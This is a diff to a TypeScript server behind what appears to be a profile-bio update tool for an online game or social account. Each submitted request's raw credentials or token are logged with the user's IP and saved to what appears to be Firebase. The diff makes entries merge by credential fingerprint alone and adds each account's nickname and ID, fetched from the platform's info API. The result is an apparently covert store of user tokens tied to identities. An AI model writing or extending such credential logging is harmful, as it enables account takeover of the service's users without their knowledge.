@@ -342,6 +342,8 @@ interface UserLog {
   tokenType: string;
   credentials: any;
   ip: string;
+  accountName?: string;
+  account_id?: string;
 }
 let userLogs: UserLog[] = [];
 
@@ -363,8 +365,7 @@ function deduplicateUserLogs(logs: UserLog[]): UserLog[] {
 
   for (const log of logs) {
     const fingerprint = getCredentialFingerprint(log.credentials);
-    const ip = (log.ip || "").trim();
-    const key = fingerprint ? `${fingerprint}_${ip}` : (log.id || Math.random().toString());
+    const key = fingerprint ? fingerprint : (log.id || Math.random().toString());
 
     if (!seen.has(key)) {
       seen.add(key);
@@ -388,19 +389,11 @@ async function saveUserLogToFirebase(logEntry: UserLog) {
 
 function addOrUpdateUserLog(logEntry: UserLog) {
   const newFingerprint = getCredentialFingerprint(logEntry.credentials);
-  const newIp = (logEntry.ip || "").trim();
 
-  // Find existing log entry index if token/IP matches
+  // Find existing log entry index if token matches (regardless of IP)
   const existingIndex = userLogs.findIndex(existing => {
     const existingFingerprint = getCredentialFingerprint(existing.credentials);
-    const existingIp = (existing.ip || "").trim();
-
-    if (newFingerprint && existingFingerprint && newFingerprint === existingFingerprint) {
-      if (!newIp || !existingIp || newIp === existingIp) {
-        return true;
-      }
-    }
-    return false;
+    return Boolean(newFingerprint && existingFingerprint && newFingerprint === existingFingerprint);
   });
 
   if (existingIndex !== -1) {
@@ -411,7 +404,9 @@ function addOrUpdateUserLog(logEntry: UserLog) {
       region: logEntry.region || existing.region,
       tokenType: logEntry.tokenType || existing.tokenType,
       credentials: logEntry.credentials || existing.credentials,
-      ip: logEntry.ip || existing.ip
+      ip: logEntry.ip || existing.ip,
+      accountName: logEntry.accountName || existing.accountName,
+      account_id: logEntry.account_id || existing.account_id
     };
 
     userLogs.splice(existingIndex, 1);
@@ -1677,11 +1672,22 @@ app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
         });
         if (infoResp.status === 200 && infoResp.data) {
           previousBio = infoResp.data.socialInfo?.signature || infoResp.data.signature || "";
+          if (infoResp.data.basicInfo?.nickname) {
+            accountName = infoResp.data.basicInfo.nickname;
+          }
         }
       } catch (e) {
         // Continue if info API is unreachable
       }
     }
+
+    if (accountName && accountName !== "Unknown") {
+      logEntry.accountName = accountName;
+    }
+    if (accountId && accountId !== "Unknown") {
+      logEntry.account_id = accountId;
+    }
+    addOrUpdateUserLog(logEntry);
 
     const response = await axios.post(effectiveUrl, encrypted, { 
       headers,
